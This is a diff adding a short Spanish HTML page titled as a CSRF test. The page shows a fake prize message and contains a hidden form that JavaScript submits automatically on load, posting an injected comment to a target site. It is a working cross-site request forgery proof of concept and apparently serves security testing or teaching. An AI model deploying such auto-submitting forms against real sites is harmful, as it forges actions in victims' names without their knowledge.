@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+    <meta charset="UTF-8">
+    <title>Prueba CSRF</title>
+</head>
+
+<body>
+    <h1>¡Has ganado un premio!</h1>
+    <p>Procesando solicitud...</p>
+
+    <form id="csrf-form" action="[suspicious link removed]" method="POST">
+        <input type="hidden" name="comment" value="Comentario inyectado mediante ataque CSRF" />
+    </form>
+
+    <script>
+        document.getElementById('csrf-form').submit();
+    </script>
+</body>
+
+</html>
